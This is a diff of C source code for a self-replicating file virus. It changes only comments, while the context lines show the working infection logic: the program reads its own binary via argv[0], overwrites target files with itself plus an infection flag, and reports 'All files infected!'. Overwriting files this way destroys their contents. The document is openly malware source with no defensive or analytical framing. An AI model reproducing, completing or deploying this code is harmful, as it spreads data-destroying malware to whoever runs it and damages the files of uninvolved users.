@@ -22,7 +22,6 @@ int is_infected(const char *filename) {
 }
 
 void infect_file(const char *target, const char *virus_path) {
-    // Read virus (this program) into buffer
     FILE *virus = fopen(virus_path, "rb");
     if (!virus) return;
     fseek(virus, 0, SEEK_END);
@@ -32,7 +31,7 @@ void infect_file(const char *target, const char *virus_path) {
     fread(virus_buf, 1, virus_size, virus);
     fclose(virus);
 
-    // Overwrite target file with virus + flag
+    // overwrite target file with virus + flag
     FILE *file = fopen(target, "wb");
     if (!file) {
         free(virus_buf);
@@ -69,10 +68,8 @@ int process_files(const char *virus_path) {
 }
 
 int main(int argc, char **argv) {
-    // argv[0] is the path to this program
     int infected = process_files(argv[0]);
     if (infected) {
-        // Payload: vypíše text pouze jednou
         printf("All files infected!\n");
     }
     else
